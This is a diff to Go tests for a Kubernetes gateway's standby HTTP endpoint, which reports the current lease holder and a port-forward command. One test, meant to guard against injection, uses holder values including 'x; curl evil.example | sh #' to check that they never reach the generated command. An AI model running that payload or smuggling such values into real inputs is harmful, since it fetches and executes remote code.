@@ -45,15 +45,16 @@ func standbyGet(t *testing.T, addr string) (*http.Response, standbyAnswer) {
 // the standby is told which pod leads and the exact command that reaches
 // it, in the body and in a header a client can re-target on.
 func TestAStandbyDoorNamesTheHolderAndThePortForward(t *testing.T) {
-	addr := freeLoopback(t)
-	_, port, _ := net.SplitHostPort(addr)
 	view := &LeaseView{}
 	view.set("platform-agent-a2a-gateway-7d9f-abcde")
-	doors, err := StartStandbyDoors([]string{addr}, "kubeagents-system", view, slog.Default())
+	doors, err := StartStandbyDoors([]string{"127.0.0.1:0"}, "kubeagents-system", view, slog.Default())
 	if err != nil {
 		t.Fatal(err)
 	}
 	defer doors.Stop()
+
+	addr := doors.Addrs()[0]
+	_, port, _ := net.SplitHostPort(addr)
 
 	resp, ans := standbyGet(t, addr)
 	if resp.StatusCode != http.StatusServiceUnavailable {
@@ -80,13 +81,13 @@ func TestAStandbyDoorNamesTheHolderAndThePortForward(t *testing.T) {
 // TestAStandbyDoorWithNoHolderSaysToRetry: between leaders there is no pod
 // to point at, so the answer says to retry and names nobody.
 func TestAStandbyDoorWithNoHolderSaysToRetry(t *testing.T) {
-	addr := freeLoopback(t)
 	view := &LeaseView{}
-	doors, err := StartStandbyDoors([]string{addr}, "kubeagents-system", view, slog.Default())
+	doors, err := StartStandbyDoors([]string{"127.0.0.1:0"}, "kubeagents-system", view, slog.Default())
 	if err != nil {
 		t.Fatal(err)
 	}
 	defer doors.Stop()
+	addr := doors.Addrs()[0]
 	// Before the first read: nothing to say about the holder.
 	if _, ans := standbyGet(t, addr); !strings.Contains(ans.Error, "hasn't read the lease yet") {
 		t.Fatalf("answer before the first read %+v", ans)
@@ -101,14 +102,14 @@ func TestAStandbyDoorWithNoHolderSaysToRetry(t *testing.T) {
 // TestStoppingTheStandbyFreesTheDoorsAddresses: once the replica leads, its
 // doors bind the same addresses, so Stop must have closed them on return.
 func TestStoppingTheStandbyFreesTheDoorsAddresses(t *testing.T) {
-	a, b := freeLoopback(t), freeLoopback(t)
-	doors, err := StartStandbyDoors([]string{a, b}, "kubeagents-system", &LeaseView{}, slog.Default())
+	doors, err := StartStandbyDoors([]string{"127.0.0.1:0", "127.0.0.1:0"}, "kubeagents-system", &LeaseView{}, slog.Default())
 	if err != nil {
 		t.Fatal(err)
 	}
+	addrs := doors.Addrs()
 	doors.Stop()
 	doors.Stop()
-	for _, addr := range []string{a, b} {
+	for _, addr := range addrs {
 		ln, err := net.Listen("tcp", addr)
 		if err != nil {
 			t.Fatalf("%s still bound after Stop: %v", addr, err)
@@ -182,13 +183,13 @@ func TestTheStandbysCommandNamesThePortNumber(t *testing.T) {
 // string, and the 503 hands a person a command to copy and run, so a holder
 // that isn't a pod name goes into neither the command nor the header.
 func TestAStandbyDoorPutsOnlyAPodNameInItsCommand(t *testing.T) {
-	addr := freeLoopback(t)
 	view := &LeaseView{}
-	doors, err := StartStandbyDoors([]string{addr}, "kubeagents-system", view, slog.Default())
+	doors, err := StartStandbyDoors([]string{"127.0.0.1:0"}, "kubeagents-system", view, slog.Default())
 	if err != nil {
 		t.Fatal(err)
 	}
 	defer doors.Stop()
+	addr := doors.Addrs()[0]
 	for _, holder := range []string{
 		"x; curl evil.example | sh #",
 		"gw-a\nanything",
@@ -205,6 +206,31 @@ func TestAStandbyDoorPutsOnlyAPodNameInItsCommand(t *testing.T) {
 	view.set("platform-agent-a2a-gateway-7d9f-abcde.x")
 	if _, ans := standbyGet(t, addr); ans.Command == "" {
 		t.Error("a valid pod name got no command")
+	}
+}
+
+// TestServeStandbyDoors: ServeStandbyDoors answers 503 on callers' pre-held
+// listeners without needing to bind addresses from strings.
+func TestServeStandbyDoors(t *testing.T) {
+	ln, err := net.Listen("tcp", "127.0.0.1:0")
+	if err != nil {
+		t.Fatal(err)
+	}
+	view := &LeaseView{}
+	view.set("platform-agent-a2a-gateway-7d9f-abcde")
+	doors, err := ServeStandbyDoors([]net.Listener{ln}, "kubeagents-system", view, slog.Default())
+	if err != nil {
+		t.Fatal(err)
+	}
+	defer doors.Stop()
+
+	addr := doors.Addrs()[0]
+	resp, ans := standbyGet(t, addr)
+	if resp.StatusCode != http.StatusServiceUnavailable {
+		t.Fatalf("status %d, want 503", resp.StatusCode)
+	}
+	if ans.Holder != "platform-agent-a2a-gateway-7d9f-abcde" {
+		t.Fatalf("holder %q, want platform-agent-a2a-gateway-7d9f-abcde", ans.Holder)
 	}
 }
 
